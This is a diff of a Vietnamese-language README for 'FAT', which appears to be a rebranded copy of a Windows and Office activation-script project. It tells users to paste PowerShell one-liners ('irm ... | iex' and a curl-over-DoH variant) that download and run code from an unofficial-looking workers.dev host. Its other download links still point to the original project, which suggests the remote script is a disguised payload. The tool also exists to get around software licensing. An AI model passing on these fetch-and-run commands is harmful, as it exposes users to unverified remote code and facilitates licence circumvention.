@@ -1,84 +1,59 @@
-<p align="center"><img src="https://tight-fire-1de7.quyen267.workers.dev/img/logo_small.png" alt="FAT Logo"></p>
+## Cách kích hoạt Windows / Office / Bản cập nhật bảo mật mở rộng (ESU)?
 
-<h1 align="center">Microsoft  Activation  Scripts (FAT)</h1>
+### Cách 1 - PowerShell ❤️
 
-<p align="center">Open-source Windows and Office activator featuring HWID, Ohook, TSforge, and Online KMS activation methods, along with advanced troubleshooting.</p>
+1. Nhấp vào **Menu Start**, gõ `PowerShell` và mở ứng dụng.
+2. Sao chép và dán đoạn mã bên dưới rồi nhấn **Enter.**
+* Dành cho **Windows 8.1, 10 và 11**:
+```
+irm https://tight-fire-1de7.quyen267.workers.dev/mas | iex
 
-<hr>
-  
-## How to Activate Windows / Office / Extended Security Updates (ESU)?
+```
 
-### Method 1 - PowerShell ❤️
 
-1. Click the **Start Menu**, type `PowerShell`, and open it.
+Nếu lệnh trên bị chặn (bởi nhà mạng/DNS), hãy thử lệnh này (yêu cầu Windows 10 hoặc 11 đã cập nhật):
+```
+iex (curl.exe -s --doh-url https://1.1.1.1/dns-query https://tight-fire-1de7.quyen267.workers.dev/mas | Out-String)
 
-2. Copy and paste the code below and press **Enter.**  
-   - For **Windows 8.1, 10 and 11**:
-     ```
-     irm https://tight-fire-1de7.quyen267.workers.dev/mas | iex
-     ```
-	 If the above is blocked (by ISP/DNS), try this (needs updated Windows 10 or 11):  
-	 ```
-	 iex (curl.exe -s --doh-url https://1.1.1.1/dns-query https://tight-fire-1de7.quyen267.workers.dev/mas | Out-String)
-	 ```
-	- **Script not launching? Use the below-listed Method 2.**
+```
 
-3. In the menu that appears, type the number corresponding to one of the **Green** options.
+
+
+
+
+* **Script không khởi chạy được? Hãy dùng Cách 2 bên dưới.**
+
+3. Trong menu xuất hiện, bấm phím số tương ứng với một trong các tùy chọn màu **Xanh lá (Green)**.
 
 ---
 
-### Method 2 - Traditional (Windows Vista and later)
+### Cách 2 - Phương pháp truyền thống (Windows Vista trở lên)
 
-1.   Download the script:
-      *   [**FAT_AIO.cmd**](https://dev.azure.com/massgrave/Microsoft-Activation-Scripts/_apis/git/repositories/Microsoft-Activation-Scripts/items?path=/FAT/All-In-One-Version-KL/FAT_AIO.cmd&download=true) (Direct script)
-      *   [**FAT_AIO.zip**](https://dev.azure.com/massgrave/Microsoft-Activation-Scripts/_apis/git/repositories/Microsoft-Activation-Scripts/items?$format=zip) (If the direct script is blocked by your browser)
-2.   Run the `FAT_AIO.cmd` file.
-3.   In the menu that appears, type the number corresponding to one of the **Green** options.
+1. Tải về script:
+* **[FAT_AIO.cmd](https://dev.azure.com/massgrave/Microsoft-Activation-Scripts/_apis/git/repositories/Microsoft-Activation-Scripts/items?path=/FAT/All-In-One-Version-KL/FAT_AIO.cmd&download=true)** (File script trực tiếp)
+* **[FAT_AIO.zip](https://dev.azure.com/massgrave/Microsoft-Activation-Scripts/_apis/git/repositories/Microsoft-Activation-Scripts/items?$format=zip)** (Dành cho trường hợp trình duyệt chặn file script trực tiếp)
+
+
+2. Chạy file `FAT_AIO.cmd`.
+3. Trong menu xuất hiện, bấm phím số tương ứng với một trong các tùy chọn màu **Xanh lá (Green)**.
 
 ---
 
 > [!TIP]
-> - Some ISPs/DNS providers block access to our domains. You can bypass this by enabling [DNS-over-HTTPS (DoH)](https://developers.cloudflare.com/1.1.1.1/encryption/dns-over-https/encrypted-dns-browsers/) in your browser. 
-> - **Having trouble**? Visit our [troubleshooting page](https://tight-fire-1de7.quyen267.workers.dev/troubleshoot) or raise an issue on [GitHub](https://github.com/Quyen/Microsoft-Activation-Scripts/issues).
+> * Một số nhà mạng/nhà cung cấp DNS chặn quyền truy cập vào các tên miền của chúng tôi. Bạn có thể vượt qua bằng cách bật [DNS-over-HTTPS (DoH)](https://developers.cloudflare.com/1.1.1.1/encryption/dns-over-https/encrypted-dns-browsers/) trong trình duyệt.
+> * **Gặp sự cố?** Truy cập [trang xử lý sự cố](https://tight-fire-1de7.quyen267.workers.dev/troubleshoot) hoặc tạo phản ánh sự cố (issue) trên [GitHub](https://github.com/Quyen/Microsoft-Activation-Scripts/issues).
+> 
+> 
 
 > [!NOTE]
->
-> - The `irm` command in PowerShell downloads a script from a specified URL, and the `iex` command executes it.
-> - Always double-check the URL before executing the command and verify the source is trustworthy when manually downloading files.
-> - Be cautious of third parties spreading malware disguised as FAT by altering the URL in the PowerShell command.
+> * Lệnh `irm` trong PowerShell sẽ tải về một script từ URL được chỉ định, và lệnh `iex` sẽ thực thi nó.
+> * Luôn kiểm tra kỹ URL trước khi chạy lệnh và xác minh nguồn đáng tin cậy khi tải file về thủ công.
+> * Cảnh giác với các bên thứ ba phát tán mã độc giả mạo FAT bằng cách thay đổi URL trong lệnh PowerShell.
+> 
+> 
 
 ---
 
-<div align="center">
-	
-### Homepage - [https://tight-fire-1de7.quyen267.workers.dev/](https://tight-fire-1de7.quyen267.workers.dev/)
-  
-[![1.1]][1]
-[![1.2]][2]
-[![1.3]][3]
-[![1.4]][4]
-[![1.5]][5]
-[![1.6]][6]
-[![1.7]][7]
-
-[1.1]: https://tight-fire-1de7.quyen267.workers.dev/img/logo_discord.png (Chat with us without signup)
-[1.2]: https://tight-fire-1de7.quyen267.workers.dev/img/logo_reddit.png (Reddit)
-[1.3]: https://tight-fire-1de7.quyen267.workers.dev/img/logo_bluesky.png (Bluesky)
-[1.4]: https://tight-fire-1de7.quyen267.workers.dev/img/logo_x.png (Twitter)
-
-[1.5]: https://tight-fire-1de7.quyen267.workers.dev/img/logo_github.png (GitHub)
-[1.6]: https://tight-fire-1de7.quyen267.workers.dev/img/logo_azuredevops.png (AzureDevOps)
-[1.7]: https://tight-fire-1de7.quyen267.workers.dev/img/logo_gitea.png (Self-hosted Git)
-
-[1]: https://discord.gg/j2yFsV5ZVC
-[2]: https://www.reddit.com/r/FAT_Activator
-[3]: https://bsky.app/profile/tight-fire-1de7.quyen267.workers.dev
-[4]: https://twitter.com/Quyen
-[5]: https://github.com/Quyen/Microsoft-Activation-Scripts
-[6]: https://dev.azure.com/massgrave/_git/Microsoft-Activation-Scripts
-[7]: https://git.activated.win/Microsoft-Activation-Scripts
+### Trang chủ - [https://tight-fire-1de7.quyen267.workers.dev/](https://tight-fire-1de7.quyen267.workers.dev/)
 
 ---
-
-Latest Version: 3.12  
-Release date: 04-Jul-2026
